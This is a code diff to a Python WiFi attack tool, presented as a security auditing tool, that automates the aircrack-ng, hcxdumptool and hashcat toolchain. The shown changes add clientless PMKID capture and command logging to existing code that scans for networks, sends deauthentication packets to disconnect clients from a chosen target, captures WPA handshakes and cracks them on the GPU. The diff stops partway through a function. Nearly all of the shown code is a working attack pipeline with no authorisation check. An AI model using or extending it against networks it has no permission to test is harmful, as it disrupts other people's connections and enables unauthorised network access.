@@ -4,8 +4,9 @@
 # Description: GPU-Accelerated WiFi Security Auditing Tool for Arch/Hyprland
 # Hardware:    NVIDIA RTX 3050 Ti (4GB VRAM) + Intel AX-series Wi-Fi
 # Author:      Elite DevOps
-# Version:     4.0.0 (Python/Rich Edition - parity with bash 3.1.4)
-# Requires:    Python 3.9+, python-rich, aircrack-ng, hcxtools, hashcat, bully
+# Version:     4.1.0 (Python/Rich Edition - parity with bash 3.1.4 + PMKID/WPS)
+# Requires:    Python 3.9+, python-rich, aircrack-ng, hcxdumptool, hcxtools,
+#              hashcat, bully, reaver (pixiewps for reaver pixie-dust)
 # Extends:     airmon_ng_gpu.sh v3.1.4
 # -----------------------------------------------------------------------------
 # PIPELINE:
@@ -72,6 +73,8 @@ cleanup_in_progress = False
 hc22000_file = ""
 hashcat_potfile = ""
 hashcat_session_name = ""
+COMMAND_LOG_FILE = ""
+_hcxdumptool_help_cache = None
 gpu_available = 0
 cuda_available = 0
 
@@ -114,6 +117,71 @@ def die(msg, code=1):
 
 
 # -----------------------------------------------------------------------------
+# PROMPTS / COMMAND LOGGING
+# Borrowed patterns from hackingtool's core.ask/prompt.simple and _cmd_logger:
+#  - blank input falls back to default; EOF exits cleanly instead of traceback
+#  - every executed command + exit code is appended to a session log
+# -----------------------------------------------------------------------------
+def ask(prompt, default=None):
+    try:
+        value = input(prompt).strip()
+    except EOFError:
+        console.print()
+        if default is not None:
+            log_debug("stdin closed (EOF) - using default value.")
+            return default
+        log_warn("stdin closed (EOF). Exiting.")
+        raise SystemExit(0)
+    if value == "" and default is not None:
+        return default
+    return value
+
+
+def validate_input(value, val_range):
+    try:
+        number = int(value)
+    except (TypeError, ValueError):
+        return None
+    return number if number in val_range else None
+
+
+def init_command_log():
+    global COMMAND_LOG_FILE
+    if not handshake_dir:
+        return
+    timestamp = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+    COMMAND_LOG_FILE = os.path.join(handshake_dir, f"session_{timestamp}.log")
+    try:
+        with open(COMMAND_LOG_FILE, "a", encoding="utf-8") as fh:
+            fh.write(f"# session start {timestamp}\n")
+    except OSError:
+        COMMAND_LOG_FILE = ""
+        return
+    subprocess.run(
+        ["chown", f"{REAL_USER}:{REAL_GROUP}", COMMAND_LOG_FILE],
+        capture_output=True,
+    )
+
+
+def log_command(cmd, returncode):
+    if not COMMAND_LOG_FILE:
+        return
+    stamp = datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    line = f"{stamp} exit={returncode} :: " + " ".join(str(c) for c in cmd) + "\n"
+    try:
+        with open(COMMAND_LOG_FILE, "a", encoding="utf-8") as fh:
+            fh.write(line)
+    except OSError:
+        pass
+
+
+def run_cmd(cmd, **kwargs):
+    result = subprocess.run(cmd, **kwargs)
+    log_command(cmd, result.returncode)
+    return result
+
+
+# -----------------------------------------------------------------------------
 # AUTO-ELEVATION
 # -----------------------------------------------------------------------------
 def elevate():
@@ -129,10 +197,10 @@ def elevate():
         else:
             REAL_USER = os.environ.get("USER", "root")
             REAL_HOME = os.environ.get("HOME", "/root")
-        REAL_GROUP = subprocess.run(
+        REAL_GROUP = run_cmd(
             ["id", "-gn", REAL_USER], capture_output=True, text=True
         ).stdout.strip()
-        REAL_UID = int(subprocess.run(
+        REAL_UID = int(run_cmd(
             ["id", "-u", REAL_USER], capture_output=True, text=True
         ).stdout.strip())
         return
@@ -184,13 +252,13 @@ def run_as_user(cmd, stdin_data=None):
 
     try:
         if stdin_data is not None:
-            result = subprocess.run(
+            result = run_cmd(
                 ["sudo", "-u", REAL_USER, "env", *env_list, *cmd],
                 input=stdin_data,
                 capture_output=True,
             )
         else:
-            result = subprocess.run(
+            result = run_cmd(
                 ["sudo", "-u", REAL_USER, "env", *env_list, *cmd],
                 capture_output=True,
             )
@@ -243,54 +311,67 @@ def cleanup():
     stop_recorder()
 
     if mon_iface:
-        subprocess.run(
+        run_cmd(
             ["pkill", "-TERM", "-f", f"airodump-ng.*{mon_iface}"],
             capture_output=True,
         )
-        subprocess.run(
+        run_cmd(
             ["pkill", "-TERM", "-f", f"aireplay-ng.*{mon_iface}"],
             capture_output=True,
         )
-        subprocess.run(
+        run_cmd(
             ["pkill", "-TERM", "-f", f"bully.*{mon_iface}"],
             capture_output=True,
         )
+        run_cmd(
+            ["pkill", "-TERM", "-f", f"reaver.*{mon_iface}"],
+            capture_output=True,
+        )
+        run_cmd(
+            ["pkill", "-TERM", "-f", f"hcxdumptool.*{mon_iface}"],
+            capture_output=True,
+        )
         time.sleep(0.5)
-        subprocess.run(
+        run_cmd(
             ["pkill", "-KILL", "-f", f"airodump-ng.*{mon_iface}"],
             capture_output=True,
         )
-        subprocess.run(
+        run_cmd(
             ["pkill", "-KILL", "-f", f"aireplay-ng.*{mon_iface}"],
             capture_output=True,
         )
+        run_cmd(
+            ["pkill", "-KILL", "-f", f"hcxdumptool.*{mon_iface}"],
+            capture_output=True,
+        )
 
-    if subprocess.run(["pgrep", "-x", "hashcat"], capture_output=True).returncode == 0:
+    if run_cmd(["pgrep", "-x", "hashcat"], capture_output=True).returncode == 0:
         log_info("Sending SIGINT to hashcat (saving session checkpoint)...")
-        subprocess.run(["pkill", "-SIGINT", "-x", "hashcat"], capture_output=True)
+        run_cmd(["pkill", "-SIGINT", "-x", "hashcat"], capture_output=True)
         time.sleep(2)
-        subprocess.run(["pkill", "-SIGKILL", "-x", "hashcat"], capture_output=True)
+        run_cmd(["pkill", "-SIGKILL", "-x", "hashcat"], capture_output=True)
 
     if mon_iface and os.path.isdir(f"/sys/class/net/{mon_iface}"):
         log_info(f"Stopping monitor mode on {mon_iface}...")
-        subprocess.run(["airmon-ng", "stop", mon_iface], capture_output=True)
+        run_cmd(["airmon-ng", "stop", mon_iface], capture_output=True)
 
     if original_nm_state == "active":
-        if subprocess.run(
+        if run_cmd(
             ["systemctl", "is-active", "--quiet", "NetworkManager"]
         ).returncode != 0:
             log_info("Restarting NetworkManager...")
-            if subprocess.run(["systemctl", "restart", "NetworkManager"]).returncode != 0:
+            if run_cmd(["systemctl", "restart", "NetworkManager"]).returncode != 0:
                 log_warn("Failed to restart NetworkManager.")
     elif original_nm_state is None:
-        subprocess.run(["systemctl", "start", "NetworkManager"], capture_output=True)
+        run_cmd(["systemctl", "start", "NetworkManager"], capture_output=True)
 
     if handshake_dir and os.path.isdir(handshake_dir):
         if hc22000_file and os.path.isfile(hc22000_file):
             dest_hash = os.path.join(handshake_dir, os.path.basename(hc22000_file))
             try:
-                shutil.copy2(hc22000_file, dest_hash)
-                subprocess.run(
+                if os.path.abspath(hc22000_file) != os.path.abspath(dest_hash):
+                    shutil.copy2(hc22000_file, dest_hash)
+                run_cmd(
                     ["chown", f"{REAL_USER}:{REAL_GROUP}", dest_hash],
                     capture_output=True,
                 )
@@ -301,8 +382,9 @@ def cleanup():
                 and os.path.getsize(hashcat_potfile) > 0):
             dest_pot = os.path.join(handshake_dir, os.path.basename(hashcat_potfile))
             try:
-                shutil.copy2(hashcat_potfile, dest_pot)
-                subprocess.run(
+                if os.path.abspath(hashcat_potfile) != os.path.abspath(dest_pot):
+                    shutil.copy2(hashcat_potfile, dest_pot)
+                run_cmd(
                     ["chown", f"{REAL_USER}:{REAL_GROUP}", dest_pot],
                     capture_output=True,
                 )
@@ -323,7 +405,7 @@ def check_deps():
     global original_nm_state
     original_nm_state = (
         "active"
-        if subprocess.run(
+        if run_cmd(
             ["systemctl", "is-active", "--quiet", "NetworkManager"]
         ).returncode == 0
         else "inactive"
@@ -338,6 +420,7 @@ def check_deps():
         "iw": "iw",
     }
     gpu_deps = {
+        "hcxdumptool": "hcxdumptool",
         "hcxpcapngtool": "hcxtools",
         "hashcat": "hashcat",
         "nvidia-smi": "nvidia-utils",
@@ -357,12 +440,12 @@ def check_deps():
         console.print("1) Install with existing package database (pacman -S)")
         console.print("2) Full system upgrade + install (pacman -Syu) [Recommended]")
         console.print("3) Exit and install manually")
-        choice = input("Selection [2]: ").strip() or "2"
+        choice = ask("Selection [2]: ", "2")
         if choice == "1":
-            if subprocess.run(["pacman", "-S", "--noconfirm", "--needed", *missing]).returncode != 0:
+            if run_cmd(["pacman", "-S", "--noconfirm", "--needed", *missing]).returncode != 0:
                 die("Failed to install dependencies.")
         elif choice == "2":
-            if subprocess.run(["pacman", "-Syu", "--noconfirm", "--needed", *missing]).returncode != 0:
+            if run_cmd(["pacman", "-Syu", "--noconfirm", "--needed", *missing]).returncode != 0:
                 die("Failed to install dependencies.")
         else:
             log_info(f"Please install: {' '.join(missing)}")
@@ -406,7 +489,7 @@ def setup_directories():
     log_info("Configuration: Handshake Storage")
     console.print(f"Default: {default_handshake_dir}")
 
-    user_hs_path = input("Press ENTER to use default, or type a custom path: ").strip()
+    user_hs_path = ask("Press ENTER to use default, or type a custom path: ", "")
 
     if not user_hs_path:
         handshake_dir = default_handshake_dir
@@ -423,17 +506,18 @@ def setup_directories():
                 os.makedirs(handshake_dir, exist_ok=True)
             except Exception:
                 die("Failed to create handshake directory")
-    subprocess.run(
+    run_cmd(
         ["chown", "-R", f"{REAL_USER}:{REAL_GROUP}", handshake_dir],
         capture_output=True,
     )
     log_success(f"Handshakes will be saved to: {handshake_dir}")
+    init_command_log()
 
     console.print()
     log_info("Configuration: Password Wordlists")
     console.print(f"Default: {default_list_dir}")
 
-    user_list_path = input("Press ENTER to use default, or type a custom path: ")
+    user_list_path = ask("Press ENTER to use default, or type a custom path: ", "")
 
     if not user_list_path:
         list_dir = default_list_dir
@@ -451,7 +535,7 @@ def setup_directories():
             except Exception:
                 die("Failed to create wordlist directory")
         log_warn(f"Directory {list_dir} created (currently empty).")
-    subprocess.run(
+    run_cmd(
         ["chown", "-R", f"{REAL_USER}:{REAL_GROUP}", list_dir],
         capture_output=True,
     )
@@ -462,7 +546,7 @@ def setup_directories():
 # -----------------------------------------------------------------------------
 def get_interfaces_by_type(target_type):
     try:
-        result = subprocess.run(["iw", "dev"], capture_output=True, text=True, timeout=5)
+        result = run_cmd(["iw", "dev"], capture_output=True, text=True, timeout=5)
     except Exception:
         return []
     interfaces = []
@@ -494,7 +578,7 @@ def select_interface():
         log_warn(f"No managed interfaces found. Detected active monitor: {' '.join(monitors)}")
         log_info("Attempting to reset interfaces...")
         for mon in monitors:
-            subprocess.run(["airmon-ng", "stop", mon], capture_output=True)
+            run_cmd(["airmon-ng", "stop", mon], capture_output=True)
         time.sleep(2)
         interfaces = get_interfaces_by_type("managed")
         if not interfaces:
@@ -510,7 +594,7 @@ def select_interface():
             console.print(f"  {idx}) {iface}")
         while True:
             try:
-                sel = int(input("Enter selection: ").strip())
+                sel = int(ask("Enter selection: "))
             except (ValueError, EOFError):
                 log_warn("Invalid selection. Try again.")
                 continue
@@ -528,7 +612,7 @@ def select_interface():
 # -----------------------------------------------------------------------------
 def detect_hardware():
     try:
-        proc = subprocess.run(["lspci"], capture_output=True, text=True, timeout=10)
+        proc = run_cmd(["lspci"], capture_output=True, text=True, timeout=10)
         if re.search(r"Network controller.*Intel", proc.stdout, re.IGNORECASE):
             log_success("Detected Intel Wi-Fi Hardware.")
             return True
@@ -538,13 +622,33 @@ def detect_hardware():
     return False
 
 
+def get_connected_ssid(iface):
+    try:
+        proc = run_cmd(
+            ["iw", "dev", iface, "link"],
+            capture_output=True, text=True, timeout=5,
+        )
+        match = re.search(r"^\s*SSID:\s*(.+)$", proc.stdout, re.MULTILINE)
+        return match.group(1).strip() if match else ""
+    except Exception:
+        return ""
+
+
 def enable_monitor_mode():
     global mon_iface
+    active_ssid = get_connected_ssid(phy_iface)
+    if active_ssid:
+        log_warn(f"{phy_iface} is currently connected to Wi-Fi network: {active_ssid}")
+        log_warn("Enabling monitor mode will disconnect this interface and may stop NetworkManager.")
+        confirm = ask("Continue and disconnect this interface? [y/N]: ", "n").lower()
+        if confirm not in ("y", "yes"):
+            die("Aborted to preserve the active Wi-Fi connection. Use a dedicated adapter for monitor mode.")
+
     log_info("Killing conflicting processes...")
-    subprocess.run(["airmon-ng", "check", "kill"], capture_output=True)
+    run_cmd(["airmon-ng", "check", "kill"], capture_output=True)
 
     log_info(f"Enabling Monitor Mode on {phy_iface}...")
-    proc = subprocess.run(
+    proc = run_cmd(
         ["airmon-ng", "start", phy_iface], capture_output=True, text=True
     )
     if proc.returncode != 0:
@@ -568,11 +672,11 @@ def enable_monitor_mode():
     if not mon_iface:
         die("Could not determine monitor interface name.")
     log_success(f"Monitor mode active on: {mon_iface}")
-    subprocess.run(["ip", "link", "set", mon_iface, "up"], capture_output=True)
+    run_cmd(["ip", "link", "set", mon_iface, "up"], capture_output=True)
 
     if detect_hardware():
         log_info("Attempting Intel optimizations (Power Save OFF)...")
-        result = subprocess.run(
+        result = run_cmd(
             ["iw", "dev", mon_iface, "set", "power_save", "off"], capture_output=True
         )
         if result.returncode != 0:
@@ -580,7 +684,7 @@ def enable_monitor_mode():
                 "      (Note: kernel-enforced power management active - normal for AX201)"
             )
     else:
-        subprocess.run(
+        run_cmd(
             ["iw", "dev", mon_iface, "set", "power_save", "off"], capture_output=True
         )
 
@@ -625,16 +729,18 @@ def scan_targets():
     log_info("Scanning for 10 seconds. Please wait...")
 
     scan_duration = 10
+    scan_cmd = [
+        "timeout", "--signal=SIGTERM", f"{scan_duration + 10}s",
+        "airodump-ng", "--band", "abg",
+        "-w", os.path.join(TMP_DIR, SCAN_PREFIX),
+        "--output-format", "csv",
+        "--write-interval", "1",
+        "--", mon_iface,
+    ]
+    log_command(scan_cmd, "started")
     with open(os.devnull, "wb") as devnull:
         scan_proc = subprocess.Popen(
-            [
-                "timeout", "--signal=SIGTERM", f"{scan_duration + 10}s",
-                "airodump-ng", "--band", "abg",
-                "-w", os.path.join(TMP_DIR, SCAN_PREFIX),
-                "--output-format", "csv",
-                "--write-interval", "1",
-                "--", mon_iface,
-            ],
+            scan_cmd,
             stdout=devnull,
             stderr=devnull,
         )
@@ -647,6 +753,7 @@ def scan_targets():
             scan_proc.wait(timeout=15)
         except subprocess.TimeoutExpired:
             scan_proc.kill()
+        log_command(scan_cmd, scan_proc.returncode)
 
     time.sleep(1)
     csv_file = os.path.join(TMP_DIR, f"{SCAN_PREFIX}-01.csv")
@@ -703,7 +810,7 @@ def scan_targets():
 
     while True:
         try:
-            selection = int(input("Select Target ID: ").strip())
+            selection = int(ask("Select Target ID: "))
         except (ValueError, EOFError):
             log_warn("Invalid selection.")
             continue
@@ -766,7 +873,7 @@ def prepare_wordlist(attack_type):
                     console.print(f"  {i}) {f}")
                 while True:
                     try:
-                        choice = int(input(f"Select primary wordlist [1-{len(files)}]: ").strip())
+                        choice = int(ask(f"Select primary wordlist [1-{len(files)}]: "))
                     except (ValueError, EOFError):
                         log_warn("Invalid selection.")
                         continue
@@ -786,9 +893,9 @@ def prepare_wordlist(attack_type):
         console.print("Options:")
         console.print(f"1) Use detected RockYou ({rockyou_path})")
         console.print("2) Enter custom path manually")
-        wl_select = input("Selection [1/2] (Default 1): ").strip() or "1"
+        wl_select = ask("Selection [1/2] (Default 1): ", "1")
         if wl_select == "2":
-            custom_wl = input("Enter full path to wordlist: ").strip()
+            custom_wl = ask("Enter full path to wordlist: ")
             if os.path.isfile(custom_wl) and os.access(custom_wl, os.R_OK):
                 final_wordlist = custom_wl
             else:
@@ -800,7 +907,7 @@ def prepare_wordlist(attack_type):
                 dest = os.path.join(TMP_DIR, "rockyou.txt")
                 try:
                     with open(dest, "wb") as out:
-                        subprocess.run(["zcat", rockyou_path], stdout=out, check=True)
+                        run_cmd(["zcat", rockyou_path], stdout=out, check=True)
                     final_wordlist = dest
                 except Exception:
                     log_warn("Failed to decompress rockyou.txt.gz")
@@ -810,7 +917,7 @@ def prepare_wordlist(attack_type):
     else:
         log_warn("RockYou wordlist not found in common locations.")
         log_info("Install with: sudo pacman -S seclists")
-        custom_wl = input("Enter full path to wordlist (or ENTER to skip): ").strip()
+        custom_wl = ask("Enter full path to wordlist (or ENTER to skip): ", "")
         if os.path.isfile(custom_wl) and os.access(custom_wl, os.R_OK):
             final_wordlist = custom_wl
         else:
@@ -877,7 +984,7 @@ def get_connected_clients(custom_csv=""):
 # -----------------------------------------------------------------------------
 def nvidia_query(query):
     try:
-        proc = subprocess.run(
+        proc = run_cmd(
             ["nvidia-smi", f"--query-gpu={query}", "--format=csv,noheader,nounits"],
             capture_output=True, text=True, timeout=10,
         )
@@ -918,7 +1025,7 @@ def probe_gpu():
 
     hashcat_info = ""
     try:
-        proc = subprocess.run(
+        proc = run_cmd(
             ["timeout", "15s", "hashcat", "-I"],
             capture_output=True, text=True, timeout=20,
         )
@@ -955,7 +1062,7 @@ def gpu_thermal_watchdog(sentinel_file, stop_event):
             return
         temp = ""
         try:
-            proc = subprocess.run(
+            proc = run_cmd(
                 ["timeout", "2s", "nvidia-smi", "--query-gpu=temperature.gpu",
                  "--format=csv,noheader,nounits"],
                 capture_output=True, text=True, timeout=5,
@@ -970,9 +1077,9 @@ def gpu_thermal_watchdog(sentinel_file, stop_event):
             with open(sentinel_file, "w") as fh:
                 fh.write(temp)
             console.print(f"\n[magenta][GPU][/magenta] THERMAL ABORT: {temp}C - stopping hashcat.")
-            subprocess.run(["pkill", "-SIGINT", "-x", "hashcat"], capture_output=True)
+            run_cmd(["pkill", "-SIGINT", "-x", "hashcat"], capture_output=True)
             time.sleep(3)
-            subprocess.run(["pkill", "-SIGKILL", "-x", "hashcat"], capture_output=True)
+            run_cmd(["pkill", "-SIGKILL", "-x", "hashcat"], capture_output=True)
             return
         console.print(f"[magenta][GPU][/magenta] Thermal: {temp}C / {GPU_TEMP_ABORT}C")
 
@@ -984,14 +1091,21 @@ def convert_cap_to_hc22000(cap_file):
     global hc22000_file
 
     timestamp = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
-    hc22000_file = os.path.join(TMP_DIR, f"{target_essid_safe}_{timestamp}.hc22000")
+    hc22000_file = os.path.join(handshake_dir, f"{target_essid_safe}_{timestamp}.hc22000")
 
     log_gpu("Phase 2: Hash Extraction")
     log_gpu(f"Input  : {cap_file}")
     log_gpu(f"Output : {hc22000_file}")
     log_info("Parsing 802.11 frames - extracting PMKID/EAPOL, stripping noise...")
 
-    proc = subprocess.run(
+    # Avoid mistaking a stale hash file from an earlier run for fresh output.
+    try:
+        if os.path.exists(hc22000_file):
+            os.remove(hc22000_file)
+    except OSError:
+        pass
+
+    proc = run_cmd(
         ["hcxpcapngtool", "-o", hc22000_file, cap_file],
         capture_output=True, text=True,
     )
@@ -1016,7 +1130,7 @@ def convert_cap_to_hc22000(cap_file):
             hash_count = sum(1 for _ in fh)
     except OSError:
         hash_count = 0
-    subprocess.run(["chown", f"{REAL_USER}:{REAL_GROUP}", hc22000_file], capture_output=True)
+    run_cmd(["chown", f"{REAL_USER}:{REAL_GROUP}", hc22000_file], capture_output=True)
     log_success(f"Extracted {hash_count} hash record(s) -> {os.path.basename(hc22000_file)}")
 
     for line in hcx_output.splitlines():
@@ -1054,7 +1168,7 @@ def select_attack_vector():
     console.print()
 
     while True:
-        vector = input("Select attack vector [A/B/C/D/E] (Default: A): ").strip().upper() or "A"
+        vector = ask("Select attack vector [A/B/C/D/E] (Default: A): ", "A").upper()
         if vector in ("A", "B", "C", "D", "E"):
             return vector
         log_err("Invalid selection. Choose A, B, C, D, or E.")
@@ -1104,7 +1218,7 @@ def run_hashcat(attack_vector):
 
     timestamp = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
     hashcat_session_name = f"wifi_{target_essid_safe}_{timestamp}"
-    hashcat_potfile = os.path.join(TMP_DIR, f"{hashcat_session_name}.pot")
+    hashcat_potfile = os.path.join(handshake_dir, f"{hashcat_session_name}.pot")
     thermal_sentinel = os.path.join(TMP_DIR, f"thermal_{timestamp}.sentinel")
 
     if gpu_available and cuda_available:
@@ -1140,7 +1254,7 @@ def run_hashcat(attack_vector):
             log_warn("best64.rule not found at default path - searching...")
             rules_file = ""
             try:
-                result = subprocess.run(
+                result = run_cmd(
                     ["find", "/usr", "/opt", REAL_HOME, "-name", "best64.rule", "-type", "f"],
                     capture_output=True, text=True,
                 )
@@ -1170,7 +1284,7 @@ def run_hashcat(attack_vector):
         console.print("  ?u?l?l?l?l?d?d?d   -> Abcde123 style")
         console.print("  ?d?d?d?d?d?d?d?d?d?d -> 10-digit numeric")
         console.print()
-        custom_mask = input("Enter mask: ").strip()
+        custom_mask = ask("Enter mask: ")
         if not custom_mask:
             log_err("No mask entered. Skipping.")
             return 3
@@ -1186,7 +1300,7 @@ def run_hashcat(attack_vector):
         console.print("Press ENTER to use the same wordlist for both halves.")
         console.print()
         second_wl = final_wordlist
-        second_input = input("Path to second wordlist (ENTER = same as first): ").strip()
+        second_input = ask("Path to second wordlist (ENTER = same as first): ", "")
         if second_input:
             if os.path.isfile(second_input) and os.access(second_input, os.R_OK):
                 second_wl = second_input
@@ -1228,8 +1342,13 @@ def run_hashcat(attack_vector):
     cmd = ["hashcat", *backend_flags, *common_flags, *attack_flags]
     log_debug(f"hashcat cmd: {' '.join(cmd)}")
 
-    hashcat_proc = subprocess.run(cmd)
+    hashcat_proc = run_cmd(cmd)
     stop_event.set()
+    if hashcat_potfile and os.path.isfile(hashcat_potfile):
+        run_cmd(
+            ["chown", f"{REAL_USER}:{REAL_GROUP}", hashcat_potfile],
+            capture_output=True,
+        )
 
     if gpu_available:
         watchdog_thread.join(timeout=1)
@@ -1345,10 +1464,12 @@ def start_recorder(capture_base):
             except UnicodeDecodeError:
                 continue
             console.print(f"[dim]{text.rstrip()}[/dim]")
-            if "WPA handshake" in text and target_bssid in text:
+            upper_text = text.upper()
+            if "WPA HANDSHAKE" in upper_text and target_bssid.upper() in upper_text:
                 log_success(f"HANDSHAKE DETECTED: {target_bssid}")
                 handshake_detected.set()
 
+    log_command(cmd, "started")
     try:
         recorder_proc = subprocess.Popen(
             cmd,
@@ -1419,7 +1540,7 @@ def attack_wpa_handshake_gpu():
                     console.print("   (No connected clients detected yet)")
                 console.print("r) Refresh Client List")
 
-                sel = input(f"Select Target [1-{option_counter - 1}] or 'r' (Default 1): ").strip() or "1"
+                sel = ask(f"Select Target [1-{option_counter - 1}] or 'r' (Default 1): ", "1")
 
                 if sel.lower() == "r":
                     log_info("Reloading client data from capture file...")
@@ -1450,14 +1571,14 @@ def attack_wpa_handshake_gpu():
             while True:
                 log_info("Sending 1 group of deauth packets...")
                 if target_mac:
-                    subprocess.run(
+                    run_cmd(
                         ["timeout", "--signal=SIGTERM", "30s",
                          "aireplay-ng", "-0", "1", "-a", target_bssid,
                          "-c", target_mac, "--", mon_iface],
                         capture_output=True,
                     )
                 else:
-                    subprocess.run(
+                    run_cmd(
                         ["timeout", "--signal=SIGTERM", "30s",
                          "aireplay-ng", "-0", "1", "-a", target_bssid,
                          "--", mon_iface],
@@ -1469,6 +1590,10 @@ def attack_wpa_handshake_gpu():
                 console.print(f"Recorder should show: 'WPA handshake: {target_bssid}'")
 
                 decision = ""
+                auto_handshake = handshake_detected.is_set()
+                if auto_handshake:
+                    log_success("Recorder detected the target handshake automatically.")
+                default_decision = "y" if auto_handshake else "r"
                 while True:
                     console.print("\nOptions:")
                     console.print("y) Handshake captured - start GPU cracking pipeline")
@@ -1476,7 +1601,10 @@ def attack_wpa_handshake_gpu():
                     console.print("r) Retry deauth (send more packets)")
                     console.print("b) Back to client selection")
                     console.print("t) Back to target (network) selection")
-                    decision = input("Choice [y/n/r/b/t] (Default: r): ").strip().lower() or "r"
+                    decision = ask(
+                        f"Choice [y/n/r/b/t] (Default: {default_decision}): ",
+                        default_decision,
+                    ).lower()
                     if decision in ("y", "n", "r", "b", "t"):
                         break
                     log_warn("Invalid option. Try again.")
@@ -1515,7 +1643,7 @@ def attack_wpa_handshake_gpu():
         if os.path.isfile(cap_file):
             capture_files = glob.glob(f"{capture_base}*")
             if capture_files:
-                subprocess.run(
+                run_cmd(
                     ["chown", f"{REAL_USER}:{REAL_GROUP}", *capture_files],
                     capture_output=True,
                 )
@@ -1525,7 +1653,7 @@ def attack_wpa_handshake_gpu():
             console.print("\nOptions:")
             console.print("r) Retry capture")
             console.print("x) Exit this attack")
-            no_cap = input("Selection [r/x] (Default: r): ").strip().lower() or "r"
+            no_cap = ask("Selection [r/x] (Default: r): ", "r").lower()
             if no_cap == "x":
                 return 0
             continue
@@ -1539,7 +1667,7 @@ def attack_wpa_handshake_gpu():
                 console.print("Options:")
                 console.print("r) Retry capture (send more deauths)")
                 console.print("x) Exit this attack")
-                extract_choice = input("Selection [r/x] (Default: r): ").strip().lower() or "r"
+                extract_choice = ask("Selection [r/x] (Default: r): ", "r").lower()
                 if extract_choice == "x":
                     return 0
                 hc22000_file = ""
@@ -1555,7 +1683,7 @@ def attack_wpa_handshake_gpu():
                 log_err("Compute session aborted - GPU thermal limit reached.")
                 log_info("Allow GPU to cool, then resume with:")
                 log_info(f"  hashcat --session={hashcat_session_name} --restore")
-                input("Press ENTER to return to the main menu...")
+                ask("Press ENTER to return to the main menu...", "")
                 return 0
             elif crack_result == 3:
                 log_info(f"Cracking skipped. Hash file: {hc22000_file}")
@@ -1570,7 +1698,7 @@ def attack_wpa_handshake_gpu():
                 console.print("a) Try a different attack vector (reuse same .hc22000)")
                 console.print("r) Re-capture handshake (full restart)")
                 console.print("x) Exit this attack")
-                retry_choice = input("Selection [a/r/x] (Default: a): ").strip().lower() or "a"
+                retry_choice = ask("Selection [a/r/x] (Default: a): ", "a").lower()
 
                 if retry_choice == "a":
                     attack_vector = select_attack_vector()
@@ -1590,21 +1718,220 @@ def attack_wpa_handshake_gpu():
 
 
 # -----------------------------------------------------------------------------
+# ATTACK: PMKID CAPTURE (CLIENTLESS, HCXDUMPTOOL) + GPU CRACK
+# -----------------------------------------------------------------------------
+def hcxdumptool_help_text():
+    global _hcxdumptool_help_cache
+    if _hcxdumptool_help_cache is None:
+        try:
+            proc = run_cmd(
+                ["hcxdumptool", "--help"],
+                capture_output=True, text=True, timeout=10,
+            )
+            _hcxdumptool_help_cache = (proc.stdout or "") + (proc.stderr or "")
+        except Exception:
+            _hcxdumptool_help_cache = ""
+    return _hcxdumptool_help_cache
+
+
+def build_hcxdumptool_cmd(filter_file, output_pcapng):
+    help_text = hcxdumptool_help_text()
+    cmd = ["hcxdumptool", "-i", mon_iface, "-o", output_pcapng]
+
+    # --enable_status was replaced by --status_interval in newer hcxdumptool.
+    if not help_text or "--enable_status" in help_text:
+        cmd.append("--enable_status=1")
+    elif "--status_interval" in help_text:
+        cmd.append("--status_interval=1")
+
+    # Keep the capture non-disruptive where supported.
+    if "--disable_deauthentication" in help_text:
+        cmd.append("--disable_deauthentication")
+    elif "--disable_deauth" in help_text:
+        cmd.append("--disable_deauth")
+
+    if filter_file:
+        if not help_text or "--filterlist_ap" in help_text:
+            cmd.append(f"--filterlist_ap={filter_file}")
+        if not help_text or "--filtermode" in help_text:
+            cmd.append("--filtermode=2")
+    return cmd
+
+
+def capture_pmkid_pcapng():
+    if not shutil.which("hcxdumptool"):
+        log_err("hcxdumptool not found. Install with: sudo pacman -S hcxdumptool")
+        return ""
+
+    timestamp = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+    output_pcapng = os.path.join(
+        handshake_dir, f"pmkid_{target_essid_safe}_{timestamp}.pcapng"
+    )
+    filter_file = os.path.join(TMP_DIR, "pmkid_filter_ap.txt")
+    try:
+        with open(filter_file, "w", encoding="utf-8") as fh:
+            fh.write(target_bssid.lower() + "\n")
+    except OSError as exc:
+        log_err(f"Could not write PMKID filter list: {exc}")
+        return ""
+
+    cmd = build_hcxdumptool_cmd(filter_file, output_pcapng)
+    duration_raw = ask("PMKID capture duration in seconds [60]: ", "60")
+    try:
+        duration = max(5, int(duration_raw))
+    except ValueError:
+        log_warn("Invalid duration - using 60 seconds.")
+        duration = 60
+
+    launch_cmd = ["timeout", "--signal=SIGTERM", f"{duration}s", *cmd]
+    log_info("Starting clientless PMKID capture (no client needs to be connected)...")
+    log_info(f"Target: {target_essid} ({target_bssid}) | Duration: {duration}s")
+    log_debug(f"hcxdumptool cmd: {' '.join(launch_cmd)}")
+    try:
+        run_cmd(launch_cmd)
+    except KeyboardInterrupt:
+        log_warn("PMKID capture interrupted by user.")
+    except OSError as exc:
+        log_err(f"Failed to launch hcxdumptool: {exc}")
+        return ""
+
+    if not os.path.isfile(output_pcapng) or os.path.getsize(output_pcapng) == 0:
+        log_err("PMKID capture produced no output file.")
+        log_warn("Possible causes: AP ignores PMKID requests, wrong channel, or adapter issue.")
+        log_warn("You can still try the WPA handshake capture option.")
+        return ""
+
+    run_cmd(
+        ["chown", f"{REAL_USER}:{REAL_GROUP}", output_pcapng],
+        capture_output=True,
+    )
+    size = os.path.getsize(output_pcapng)
+    log_success(f"PMKID capture saved: {output_pcapng} ({size} bytes)")
+    return output_pcapng
+
+
+def attack_pmkid_gpu():
+    global hc22000_file, hashcat_potfile, final_wordlist
+
+    pcap_file = capture_pmkid_pcapng()
+    if not pcap_file:
+        return 0
+
+    attack_vector = select_attack_vector()
+    log_info(f"Attack vector selected: {attack_vector}")
+    if attack_vector in ("A", "D"):
+        prepare_wordlist(attack_vector)
+    if attack_vector in ("A", "D") and not final_wordlist:
+        log_warn("No valid wordlist/directory available. Dictionary and Combination attacks disabled.")
+
+    while True:
+        if convert_cap_to_hc22000(pcap_file) != 0:
+            console.print("\nHash extraction failed.")
+            console.print("Options:")
+            console.print("r) Capture PMKID again")
+            console.print("x) Exit this attack")
+            extract_choice = ask("Selection [r/x] (Default: r): ", "r").lower()
+            if extract_choice == "x":
+                return 0
+            pcap_file = capture_pmkid_pcapng()
+            if not pcap_file:
+                return 0
+            continue
+
+        crack_result = run_hashcat(attack_vector)
+        if crack_result == 0:
